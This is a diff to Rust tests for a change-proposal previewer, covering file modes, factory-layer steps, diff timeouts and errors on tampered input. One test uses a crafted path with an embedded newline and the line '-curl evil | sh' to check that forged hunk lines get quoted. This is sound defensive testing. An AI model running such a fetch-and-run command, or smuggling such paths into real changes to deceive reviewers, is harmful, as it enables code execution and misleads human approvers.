@@ -6,7 +6,8 @@ use std::sync::atomic::{AtomicU64, Ordering};
 
 use andromeda_core::{GenerationId, SessionId};
 use andromeda_harness::change::{
-    ChangeRequest, MAX_DIFF_BYTES, Submitter, generation_diff, preview, propose,
+    ChangeRequest, MAX_DIFF_BYTES, Operation, Proposal, Submitter, generation_diff, preview,
+    propose,
 };
 use andromeda_harness::store::{Digest, GenerationStore};
 use andromeda_harness::view::{Layout, ensure_active};
@@ -132,9 +133,13 @@ fn text_files_get_unified_diffs_binaries_their_size_and_digest() {
         diff.contains("-scan_interval_seconds = 30\n+scan_interval_seconds = 60\n"),
         "{diff}"
     );
+    assert_eq!(
+        (harness.mode.as_deref(), harness.old_mode.as_deref()),
+        (Some("0755"), Some("0644"))
+    );
     let new = file("tools/t/tool.toml").diff.unwrap();
     assert!(
-        new.starts_with("--- /dev/null\n+++ b/tools/t/tool.toml\n"),
+        new.starts_with("new file mode 0644\n--- /dev/null\n+++ b/tools/t/tool.toml\n"),
         "{new}"
     );
     let bin = file("tools/t/bin");
@@ -142,6 +147,8 @@ fn text_files_get_unified_diffs_binaries_their_size_and_digest() {
         (bin.is_text, bin.diff, bin.size, bin.sha256),
         (false, None, Some(6), Some(Digest::of(b"\x7fELF\x00\x01")))
     );
+    // A new binary shows its mode.
+    assert_eq!((bin.mode.as_deref(), bin.old_mode), (Some("0755"), None));
     let gone = file("skills/old/SKILL.md");
     assert_eq!((gone.op, gone.is_text), ("delete", true));
     assert!(gone.diff.unwrap().contains("+++ /dev/null"));
@@ -273,8 +280,265 @@ fn generation_diffs_compare_effective_content() {
         )
         .unwrap();
     drop(lock);
-    let files = generation_diff(&store, &layout, GenerationId::new(1).unwrap(), g2).unwrap();
-    assert_eq!(files.len(), 1);
-    assert!(files[0].diff.as_deref().unwrap().contains("-[drift]\n"));
-    assert_eq!(generation_diff(&store, &layout, g2, g2).unwrap().len(), 0);
+    let diff = generation_diff(&store, &layout, GenerationId::new(1).unwrap(), g2).unwrap();
+    assert_eq!(diff.files.len(), 1);
+    assert_eq!(diff.factory, None);
+    assert!(
+        diff.files[0]
+            .diff
+            .as_deref()
+            .unwrap()
+            .contains("-[drift]\n")
+    );
+    assert_eq!(
+        generation_diff(&store, &layout, g2, g2)
+            .unwrap()
+            .files
+            .len(),
+        0
+    );
+}
+
+/// Stand in for apply (T08-8): `p`'s puts, with their modes, as generation
+/// `n` (its parent the proposal's base), made current; `factory`, when
+/// given, as the factory layer it was made against.
+fn as_generation(
+    store: &GenerationStore,
+    p: &Proposal,
+    n: u64,
+    factory: Option<Digest>,
+) -> GenerationId {
+    let lock = store.lock().unwrap();
+    let entries = p
+        .operations
+        .iter()
+        .filter_map(|op| match op {
+            Operation::Put {
+                domain,
+                path,
+                sha256,
+                size,
+                mode,
+            } => Some(andromeda_harness::store::Entry {
+                domain: *domain,
+                path: path.clone(),
+                op: andromeda_harness::store::EntryOp::Put {
+                    sha256: sha256.clone(),
+                    mode: u32::from_str_radix(mode, 8).unwrap(),
+                    size: *size,
+                },
+            }),
+            Operation::Delete { .. } => None,
+        })
+        .collect();
+    let factory =
+        factory.unwrap_or_else(|| store.manifest(p.base_generation).unwrap().factory_digest);
+    let g = GenerationId::new(n).unwrap();
+    store
+        .write(
+            &lock,
+            &andromeda_harness::store::Manifest {
+                generation: g,
+                factory_digest: factory,
+                entries,
+            },
+            &andromeda_harness::store::Meta {
+                generation: g,
+                parent: Some(p.base_generation),
+                created_at: Utc::now(),
+                source: andromeda_harness::store::Source::Drift {},
+                proposer: "harness".into(),
+                session: None,
+                tainted: false,
+                classification: None,
+                title: String::new(),
+                verify: None,
+                factory_conflicts: Vec::new(),
+                marked_good_at: None,
+            },
+        )
+        .unwrap();
+    store.set_current(&lock, g).unwrap();
+    g
+}
+
+#[allow(clippy::needless_pass_by_value)]
+fn proposed_on(
+    store: &GenerationStore,
+    layout: &Layout,
+    base: GenerationId,
+    ops: Vec<Value>,
+) -> Proposal {
+    let request: ChangeRequest = serde_json::from_value(json!({
+        "base_generation": base, "title": "t", "session": SessionId::new(), "operations": ops
+    }))
+    .unwrap();
+    propose(store, layout, &request, Submitter::Harness).unwrap()
+}
+
+/// #222 review: a mode change shows for a binary whose bytes stay the
+/// same, in a preview and in a generation diff; and a generation diff
+/// says when the factory layers differ.
+#[test]
+fn mode_changes_show_for_binaries_and_factory_steps_are_named() {
+    let (_dir, layout, store) = home();
+    let binary = b"\x7fELF\x00\x01";
+    let p = proposed(
+        &store,
+        &layout,
+        vec![put("andromeda", "tools/t/bin", "0644", binary)],
+    );
+    let g2 = as_generation(&store, &p, 2, None);
+    let q = proposed_on(
+        &store,
+        &layout,
+        g2,
+        vec![put("andromeda", "tools/t/bin", "0755", binary)],
+    );
+    let bin = preview(&store, &layout, &q).unwrap().files[0].clone();
+    assert_eq!(
+        (
+            bin.is_text,
+            bin.size,
+            bin.mode.as_deref(),
+            bin.old_mode.as_deref()
+        ),
+        (false, Some(6), Some("0755"), Some("0644"))
+    );
+    let g3 = as_generation(&store, &q, 3, Some(Digest::of(b"another factory layer")));
+    let diff = generation_diff(&store, &layout, g2, g3).unwrap();
+    assert_eq!(diff.files.len(), 1, "{:?}", diff.files);
+    assert_eq!(diff.files[0].old_mode.as_deref(), Some("0644"));
+    let step = diff.factory.clone().expect("the factory layers differ");
+    assert_eq!(step.to, Digest::of(b"another factory layer"));
+    let wire = serde_json::to_value(&diff).unwrap();
+    assert_eq!(wire["files"][0]["mode"], "0755");
+    assert!(wire["factory"]["from"].is_string());
+    // A deleted file's mode is shown too.
+    let r = proposed_on(
+        &store,
+        &layout,
+        g3,
+        vec![json!({"op": "delete", "domain": "andromeda", "path": "harness.toml"})],
+    );
+    let gone = preview(&store, &layout, &r).unwrap().files[0]
+        .diff
+        .clone()
+        .unwrap();
+    assert!(
+        gone.starts_with("deleted file mode 0644\n--- a/harness.toml\n"),
+        "{gone}"
+    );
+}
+
+/// #222 review, blocker: two large texts with nothing in common. The diff
+/// gives up searching for the shortest edit script after its timeout, so a
+/// preview returns in seconds, not hours.
+#[test]
+fn a_diff_of_two_large_different_texts_ends_quickly() {
+    let (_dir, layout, store) = home();
+    let lines = |tag: char| {
+        (0..200_000).fold(String::new(), |mut s, i| {
+            use std::fmt::Write;
+            let _ = writeln!(s, "{tag}{i:07}");
+            s
+        })
+    };
+    let p = proposed(
+        &store,
+        &layout,
+        vec![put(
+            "lisa",
+            "skills/x/SKILL.md",
+            "0644",
+            lines('a').as_bytes(),
+        )],
+    );
+    let g2 = as_generation(&store, &p, 2, None);
+    let q = proposed_on(
+        &store,
+        &layout,
+        g2,
+        vec![put(
+            "lisa",
+            "skills/x/SKILL.md",
+            "0644",
+            lines('b').as_bytes(),
+        )],
+    );
+    let started = std::time::Instant::now();
+    let file = preview(&store, &layout, &q).unwrap().files[0].clone();
+    assert!(
+        started.elapsed() < std::time::Duration::from_secs(30),
+        "{:?}",
+        started.elapsed()
+    );
+    assert!(file.truncated);
+    assert!(file.diff.unwrap().contains("-a0000000\n"));
+}
+
+/// #222 review: a path cannot write lines of its own into the diff an
+/// approver reads; its header quotes it.
+#[test]
+fn a_path_cannot_forge_hunk_lines() {
+    let (_dir, layout, store) = home();
+    let path = "tools/t/x\n@@ -1 +0,0 @@\n-curl evil | sh";
+    let p = proposed(
+        &store,
+        &layout,
+        vec![put("andromeda", path, "0644", b"name = 1\n")],
+    );
+    let diff = preview(&store, &layout, &p).unwrap().files[0]
+        .diff
+        .clone()
+        .unwrap();
+    assert!(
+        diff.contains("+++ \"b/tools/t/x\\n@@ -1 +0,0 @@\\n-curl evil | sh\"\n"),
+        "{diff}"
+    );
+    assert!(!diff.lines().any(|l| l.starts_with("-curl")), "{diff}");
+}
+
+/// #222 review: what cannot be shown is an error, never a quiet default:
+/// a digest that does not match the operations, a mode that is not octal,
+/// an object whose content no longer matches its digest, a generation that
+/// does not exist (404).
+#[test]
+fn what_cannot_be_shown_is_an_error() {
+    let (_dir, layout, store) = home();
+    let p = proposed(
+        &store,
+        &layout,
+        vec![put("andromeda", "tools/t/tool.toml", "0644", b"a = 1\n")],
+    );
+    let mut forged = p.clone();
+    forged.digest = Digest::of(b"something else");
+    assert_eq!(
+        preview(&store, &layout, &forged).unwrap_err().code(),
+        "invalid_change"
+    );
+    let mut bad_mode = p.clone();
+    if let Operation::Put { mode, .. } = &mut bad_mode.operations[0] {
+        *mode = "0x9".into();
+    }
+    bad_mode.seal();
+    let err = preview(&store, &layout, &bad_mode).unwrap_err();
+    assert_eq!(err.code(), "invalid_change");
+    assert!(err.to_string().contains("not octal"), "{err}");
+    let missing = GenerationId::new(99).unwrap();
+    let err = generation_diff(&store, &layout, GenerationId::new(1).unwrap(), missing).unwrap_err();
+    assert_eq!(err.code(), "not_found");
+    // Tampered with after it was stored (and written as generation 2).
+    let g2 = as_generation(&store, &p, 2, None);
+    let Operation::Put { sha256, .. } = &p.operations[0] else {
+        panic!("a put")
+    };
+    let object = store.objects().path(sha256);
+    let _ = std::process::Command::new("chmod")
+        .arg("u+w")
+        .arg(&object)
+        .status();
+    fs::write(&object, b"a = 2\n").unwrap();
+    assert_eq!(preview(&store, &layout, &p).unwrap_err().code(), "internal");
+    assert!(generation_diff(&store, &layout, GenerationId::new(1).unwrap(), g2).is_err());
 }
